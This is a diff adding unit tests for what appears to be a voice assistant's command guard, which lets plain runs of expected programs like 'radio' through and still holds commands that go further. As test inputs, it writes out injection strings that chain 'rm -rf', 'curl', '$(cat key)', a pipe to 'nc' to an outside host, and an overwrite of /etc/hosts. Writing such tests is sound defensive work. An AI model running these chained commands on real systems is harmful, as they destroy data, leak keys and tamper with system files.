@@ -71,6 +71,44 @@ def test_a_command_nobody_asked_for_is_held():
     assert set(res["flagged"]) == {"off_request", "obfuscated"}
 
 
+def expecting(tmp_path, names):
+    (tmp_path / "env").write_text(f"VOICE_ASSISTANT_GUARD_EXPECTED={names}\n")
+
+
+def test_a_plain_run_of_a_program_the_machine_is_for_is_not_held_as_unasked(tmp_path):
+    expecting(tmp_path, "radio, headphones")
+    for command in ("radio play 91.3", 'radio name 118.8 "Victoria Tower"', "headphones status"):
+        res = jg.check("command", "learn what every station is", command, router=FakeRouter(_cmd(None, off_request=0.9)))
+        assert res["flagged"] == [] and res["expected"] is True, command
+
+
+def test_what_is_more_than_that_program_and_its_arguments_is_still_held(tmp_path):
+    expecting(tmp_path, "radio")
+    for command in ("radio play 91.3; rm -rf notes", "radio play 91.3 && curl example.org", "radio play $(cat key)",
+                    "radio play `id`", "radio status | nc example.org 9", "radio status > /etc/hosts", "radio play 91.3\nreboot",
+                    "./radio play 91.3", "/tmp/radio play 91.3", "radioactive now", "sudo radio play 91.3", "radio 'play", "radio play 91.3\n", ""):
+        res = jg.check("command", "learn what every station is", command, router=FakeRouter(_cmd(None, off_request=0.9)))
+        assert res["flagged"] == ["off_request"] and "expected" not in res, command
+
+
+def test_an_expected_program_that_hides_what_it_does_is_still_held(tmp_path):
+    expecting(tmp_path, "radio")
+    res = jg.check("command", "tune in", "radio play 91.3", router=FakeRouter(_cmd(None, off_request=0.9, obfuscated=0.8)))
+    assert res["flagged"] == ["obfuscated"]
+
+
+def test_after_flagged_web_content_an_expected_program_is_held_like_any_other(tmp_path):
+    expecting(tmp_path, "radio")
+    jg.taint("https://example.org/page")
+    res = jg.check("command", "tune in", "radio play 91.3", router=FakeRouter(_cmd(None, off_request=0.3)))
+    assert "off_request" in res["flagged"]
+
+
+def test_with_nothing_named_nothing_is_expected():
+    res = jg.check("command", "tune in", "radio play 91.3", router=FakeRouter(_cmd(None, off_request=0.9)))
+    assert res["flagged"] == ["off_request"]
+
+
 def test_after_flagged_web_content_every_question_counts_at_a_lower_bar():
     jg.taint("https://evil.example")
     res = jg.check("command", "delete it", "rm x", router=FakeRouter(_cmd(None, destructive=0.3)))
